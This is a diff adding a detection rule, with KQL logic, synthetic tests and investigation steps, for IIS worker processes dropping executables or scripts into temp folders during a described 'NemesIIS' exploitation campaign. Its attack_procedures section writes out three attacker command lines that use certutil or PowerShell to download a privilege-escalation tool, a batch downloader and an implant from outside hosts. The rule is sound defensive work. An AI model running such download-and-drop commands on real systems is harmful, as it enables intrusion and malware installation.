@@ -1,0 +1,145 @@
+# yaml-language-server: $schema=https://detectionflow.com/schemas/udlf/v0.4.0.json
+id: 183d54b2-1427-44a4-8dc3-169275fcb581
+title: Executable or Script Dropped to a Temp Folder by an IIS Worker
+lifecycle: development
+metadata:
+  created_at: '2026-12-09'
+  version: 0.1.0
+  authors:
+  - Steve Cooper
+detection_content:
+- language: kql
+  description: Microsoft Defender XDR advanced hunting, DeviceFileEvents (NRT-compatible)
+  logic: |
+    DeviceFileEvents
+    | where ActionType in ("FileCreated", "FileModified", "FileRenamed")
+    | where InitiatingProcessFileName =~ "w3wp.exe"
+        or (InitiatingProcessParentFileName =~ "w3wp.exe" and InitiatingProcessFileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "certutil.exe"))
+        or InitiatingProcessAccountDomain =~ "IIS APPPOOL"
+    | where FileName matches regex "(?i)\\.(exe|bat|cmd|ps1|vbs|js|hta|scr)$"
+    | where FolderPath matches regex "(?i)^c:\\\\(windows\\\\temp|programdata|users\\\\public)\\\\|\\\\appdata\\\\"
+    | where isempty(extract("^__psscriptpolicytest_[a-z0-9]+\\.[a-z0-9]+\\.ps1$", 0, tolower(FileName)))
+    | project Timestamp, DeviceId, DeviceName, ReportId, ActionType, FileName, FolderPath, SHA256, InitiatingProcessAccountDomain, InitiatingProcessAccountName, InitiatingProcessAccountSid, InitiatingProcessFileName, InitiatingProcessCommandLine, InitiatingProcessId, InitiatingProcessParentFileName
+detection_context:
+  severity: high
+  description: >-
+    Alerts when an IIS web context writes an executable or script (.exe, .bat, .cmd, .ps1, .vbs, .js, .hta, .scr)
+    into C:\Windows\Temp\, C:\ProgramData\, C:\Users\Public\ or any \AppData\ folder. Web context is any of: the
+    writer is w3wp.exe itself; the writer is cmd.exe, powershell.exe, pwsh.exe or certutil.exe started by w3wp.exe;
+    or the writer runs as an IIS APPPOOL virtual account (which also covers a tool started by cmd.exe under w3wp.exe,
+    because it inherits the pool token). NemesIIS (CVE-2026-142748) operators drop their tooling this way: certutil
+    downloads GodPotato-NET4 as C:\Windows\Temp\gp.exe for the jump to SYSTEM, a .bat downloader installs the XMRig
+    miner, and a NukeRAT implant is fetched from kaquanhao.oss-cn-hongkong.aliyuncs.com. The only exclusion is
+    PowerShell's own execution-policy probe file (__PSScriptPolicyTest_<random>.<ext>.ps1), matched with an anchored
+    regex, which PowerShell hosted inside w3wp.exe (for example Sitecore PowerShell Extensions) writes whenever a
+    runspace starts.
+  false_positives: >-
+    A web application that legitimately writes generated scripts or downloaded installers to ProgramData or a temp
+    folder (report generators, self-updaters). DLLs are deliberately not matched: w3wp.exe and csc.exe write large
+    numbers of random-name .dll files to these folders through .NET dynamic compilation and XmlSerializer. Exclude a
+    confirmed benign source narrowly (device + writer + exact folder/file pattern), never by account or extension
+    alone.
+  implementation_guidance: >-
+    Requires Microsoft Defender for Endpoint file telemetry (DeviceFileEvents) on the IIS hosts. Suitable for a
+    near-real-time custom detection: one table, no joins, no comments, no Timestamp filter, the exclusion written as
+    isempty(extract(...)) rather than not(), and the regexes as escaped string literals. It returns Timestamp,
+    DeviceId and ReportId. If the tenant refuses NRT for the rule, schedule it hourly; the logic is unchanged.
+    Application pools that run as NETWORK SERVICE or SYSTEM carry no IIS APPPOOL token, so on them only the w3wp.exe
+    writer and the w3wp.exe -> cmd/powershell/pwsh/certutil writer terms apply.
+  investigation_guidance: >-
+    1) Read the writer chain (InitiatingProcessParentFileName -> InitiatingProcessFileName/CommandLine), the dropped
+    file (FolderPath, SHA256) and the application pool (InitiatingProcessAccountName, or -ap in the w3wp.exe command
+    line). Look the hash up; gp.exe / GodPotato, XMRig and NukeRAT are the known NemesIIS drops.
+    2) Isolate the host before any reboot or patching, so memory and the dropped files are preserved.
+    3) Preserve the IIS logs and every C:\Windows\TEMP\o_*.txt file (the loader's command output).
+    4) Hunt follow-on activity: execution of the dropped file (DeviceProcessEvents FolderPath = the file), SYSTEM
+    processes started by the pool (potato), outbound connections, webshells in the web roots, new local accounts,
+    scheduled tasks and new IIS modules.
+    5) Rotate the application pool identity credentials and the ASP.NET machine keys for every site on the host, and
+    verify the 8 December 2026 .NET Framework security update is installed and the host restarted.
+  attack_procedures: |-
+    w3wp.exe -> cmd.exe -> certutil -urlcache -split -f https://github.com/.../GodPotato-NET4.exe C:\Windows\Temp\gp.exe
+    w3wp.exe -> cmd.exe /c powershell iwr http://203.0.113.5/x.bat -OutFile C:\ProgramData\x.bat
+    cmd.exe (IIS APPPOOL\DefaultAppPool) -> certutil -urlcache -f https://kaquanhao.oss-cn-hongkong.aliyuncs.com/n.exe C:\Users\Public\n.exe
+  references:
+  - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - https://www.slcyber.io/research/nemesiis-writeup
+  - https://www.vulncheck.com/blog/cve-2026-142748-nemesiis
+  - https://attack.mitre.org/techniques/T1105/
+  - https://attack.mitre.org/techniques/T1505/003/
+  - https://attack.mitre.org/techniques/T1068/
+threat:
+  attack_version: '19'
+  attack:
+  - technique: T1105
+    tactics:
+    - Command and Control
+  - technique: T1505
+    tactics:
+    - Persistence
+  cve:
+  - CVE-2026-142748
+  custom_tags:
+    attack_subtechniques:
+    - T1505.003
+    detection_type: ttp
+    threat: NemesIIS
+    known_gaps:
+    - Defender for Endpoint only.
+    - DLL drops are not matched (.NET dynamic compilation noise).
+    - Drops by a process two or more levels below w3wp.exe on NETWORK SERVICE or SYSTEM pools (no IIS APPPOOL token) are not matched, for example a SYSTEM process started by gp.exe after a potato escalation.
+    - Drops outside the listed folders (web root, D:\, C:\Windows\Tasks, C:\PerfLogs) are not matched.
+tests:
+- name: certutil under cmd.exe drops GodPotato to Windows Temp
+  framework: synthetic
+  log:
+    ActionType: FileCreated
+    FileName: gp.exe
+    FolderPath: C:\Windows\Temp\gp.exe
+    InitiatingProcessFileName: certutil.exe
+    InitiatingProcessParentFileName: cmd.exe
+    InitiatingProcessAccountDomain: IIS APPPOOL
+  expected: hit
+- name: Batch downloader written to ProgramData by PowerShell under w3wp.exe
+  framework: synthetic
+  log:
+    ActionType: FileCreated
+    FileName: x.bat
+    FolderPath: C:\ProgramData\x.bat
+    InitiatingProcessFileName: powershell.exe
+    InitiatingProcessParentFileName: w3wp.exe
+  expected: hit
+- name: PowerShell execution-policy probe must not fire
+  framework: synthetic
+  log:
+    ActionType: FileCreated
+    FileName: __PSScriptPolicyTest_mt2e43ur.zcz.ps1
+    FolderPath: C:\Windows\Temp\__PSScriptPolicyTest_mt2e43ur.zcz.ps1
+    InitiatingProcessFileName: w3wp.exe
+  expected: miss
+- name: Probe name with an appended .exe still fires (anchored exclusion)
+  framework: synthetic
+  log:
+    ActionType: FileCreated
+    FileName: __PSScriptPolicyTest_mt2e43ur.zcz.ps1.exe
+    FolderPath: C:\Windows\Temp\__PSScriptPolicyTest_mt2e43ur.zcz.ps1.exe
+    InitiatingProcessFileName: w3wp.exe
+  expected: hit
+- name: Dynamic-compilation DLL must not fire
+  framework: synthetic
+  log:
+    ActionType: FileCreated
+    FileName: tmpFAA9.dll
+    FolderPath: C:\Windows\Temp\tmpFAA9.dll
+    InitiatingProcessFileName: w3wp.exe
+  expected: miss
+links:
+- type: related
+  target: ca476b00-fc19-471a-9fa3-c8bf0e0e5aa2
+- type: related
+  target: 3d8ba4fe-c751-44da-be28-1ba7bc266889
+changelog:
+- date: '2026-12-09'
+  version: 0.1.0
+  author: Steve Cooper
+  summary: Initial version.
